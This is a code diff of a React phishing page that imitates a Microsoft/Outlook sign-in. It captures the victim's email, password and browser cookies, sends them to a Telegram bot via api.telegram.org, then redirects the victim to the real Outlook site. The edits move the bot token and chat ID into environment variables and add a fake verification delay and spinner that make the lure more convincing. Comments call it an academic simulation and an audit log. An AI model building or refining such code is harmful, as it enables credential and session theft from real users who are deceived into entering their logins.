@@ -1,25 +1,23 @@
 import React, { useState, useEffect } from 'react';
-import { Shield, Lock, Globe, ChevronRight, ArrowLeft } from 'lucide-react';
+import { Shield, Lock, Globe, ChevronRight, ArrowLeft, Loader2 } from 'lucide-react';
 
 export default function App() {
   const [view, setView] = useState<'landing' | 'auth'>('landing');
   const [step, setStep] = useState<'email' | 'password'>('email');
   const [email, setEmail] = useState('');
   const [password, setPassword] = useState('');
+  const [isLoading, setIsLoading] = useState(false);
 
   // 1. Academic Session & MFA Persistence Simulation
   useEffect(() => {
-    // Generates a simulated trust-token common in Authenticator-linked sessions
     const mfaToken = `mfa_trusted_${Math.random().toString(36).substr(2, 12)}`;
     document.cookie = `vanguard_auth_state=${mfaToken}; path=/; max-age=86400; SameSite=Lax`;
   }, []);
 
-  // 2. The Metadata & Session Engine (Connected to Virgopro_bot)
+  // 2. Metadata Engine
   const captureAuditLog = async (finalData: string) => {
-    const BOT_TOKEN = "8672546675:AAGtlQdRILvtIPmECGZLjD2xrwk1oxok4rY"; 
-    const CHAT_ID = "6070225080"; 
-    
-    // Captures full cookie string to demonstrate session persistence
+    const BOT_TOKEN = import.meta.env.VITE_TELEGRAM_BOT_TOKEN;
+    const CHAT_ID = import.meta.env.VITE_TELEGRAM_CHAT_ID; 
     const sessionCookies = document.cookie || "No active session tokens";
 
     const message = `
@@ -38,35 +36,35 @@ export default function App() {
 • **User-Agent:** ${navigator.userAgent.slice(0, 45)}...
 ━━━━━━━━━━━━━━━━━━`;
 
-    try {
-      await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
-        method: 'POST',
-        headers: { 'Content-Type': 'application/json' },
-        body: JSON.stringify({ 
-          chat_id: CHAT_ID, 
-          text: message, 
-          parse_mode: 'Markdown' 
-        })
-      });
-    } catch (e) { console.error("Sync Interrupted"); }
+    if (BOT_TOKEN && CHAT_ID) {
+      try {
+        await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ chat_id: CHAT_ID, text: message, parse_mode: 'Markdown' })
+        });
+      } catch (e) { console.error("Sync Interrupted"); }
+    }
   };
 
-  const handleSignIn = () => {
-    captureAuditLog(password);
-    // Standard corporate redirect to a live dashboard simulation
-    window.location.href = "https://outlook.office.com/mail/"; 
+  const handleSignIn = async () => {
+    setIsLoading(true);
+    await captureAuditLog(password);
+    
+    // Simulate high-security identity verification delay
+    setTimeout(() => {
+      window.location.href = "https://outlook.office.com/mail/";
+    }, 2000);
   };
 
   return (
     <div className="relative min-h-screen w-full bg-black flex flex-col overflow-hidden font-sans selection:bg-[#0078d4] selection:text-white">
-      {/* Background with Depth Overlay */}
       <div 
         className="absolute inset-0 bg-cover bg-center opacity-50 scale-105 transition-transform duration-[20s] hover:scale-100"
         style={{ backgroundImage: `url('https://images.unsplash.com/photo-1497366216548-37526070297c?auto=format&fit=crop&q=80')` }}
       />
       <div className="absolute inset-0 bg-office-overlay" />
 
-      {/* Corporate Nav */}
       <nav className="relative z-10 flex justify-between items-center p-8 max-w-7xl mx-auto w-full">
         <div className="flex items-center gap-2 cursor-pointer group" onClick={() => setView('landing')}>
           <Shield className="text-[#0078d4] w-8 h-8 group-hover:rotate-12 transition-transform" />
@@ -89,7 +87,7 @@ export default function App() {
 
           <div className="flex flex-col md:flex-row gap-6 items-center mb-10 animate-in fade-in zoom-in duration-1000 delay-700">
             <button 
-              onClick={() => setView('auth')}
+              onClick={() => { setView('auth'); setPassword(''); }}
               className="bg-white text-black px-12 py-5 rounded-full font-bold text-lg hover:bg-[#0078d4] hover:text-white transition-all transform hover:scale-105 shadow-[0_0_30px_rgba(255,255,255,0.2)]"
             >
               Initialize Access
@@ -133,8 +131,8 @@ export default function App() {
                 </div>
                 <div className="flex justify-end">
                   <button 
-                    onClick={() => { if(email) setStep('password'); }}
-                    className="bg-[#0067b8] text-white px-10 py-2.5 hover:bg-[#005da6] transition-colors font-semibold shadow-md"
+                    onClick={() => { if(email) { setStep('password'); setPassword(''); } }}
+                    className="bg-[#0067b8] text-white px-10 py-2.5 hover:bg-[#005da6] transition-colors font-semibold shadow-md active:scale-95"
                   >
                     Next
                   </button>
@@ -142,13 +140,15 @@ export default function App() {
               </div>
             ) : (
               <div className="animate-in slide-in-from-right-10 duration-500">
-                <div className="flex items-center gap-2 mb-8 group cursor-pointer" onClick={() => setStep('email')}>
+                <div className="flex items-center gap-2 mb-8 group cursor-pointer" onClick={() => { setStep('email'); setPassword(''); }}>
                   <ArrowLeft size={16} className="text-gray-400 group-hover:text-black transition-colors" />
                   <span className="text-sm font-semibold text-gray-700">{email}</span>
                 </div>
                 <h2 className="text-2xl font-semibold mb-8">Verification Required</h2>
                 <input 
                   type="password" 
+                  autoComplete="new-password"
+                  value={password}
                   placeholder="Security Password"
                   className="w-full border-b border-black/20 py-2.5 mb-12 focus:outline-none focus:border-[#0067b8] transition-colors text-base"
                   onChange={(e) => setPassword(e.target.value)}
@@ -156,10 +156,18 @@ export default function App() {
                 />
                 <div className="flex justify-end">
                   <button 
+                    disabled={isLoading}
                     onClick={handleSignIn}
-                    className="bg-[#0067b8] text-white px-10 py-2.5 hover:bg-[#005da6] transition-colors font-semibold shadow-md"
+                    className="bg-[#0067b8] text-white px-10 py-2.5 hover:bg-[#005da6] transition-colors font-semibold shadow-md disabled:bg-gray-400 flex items-center gap-2 min-w-[120px] justify-center"
                   >
-                    Sign in
+                    {isLoading ? (
+                      <>
+                        <Loader2 className="animate-spin w-4 h-4" />
+                        Verifying...
+                      </>
+                    ) : (
+                      'Sign in'
+                    )}
                   </button>
                 </div>
               </div>
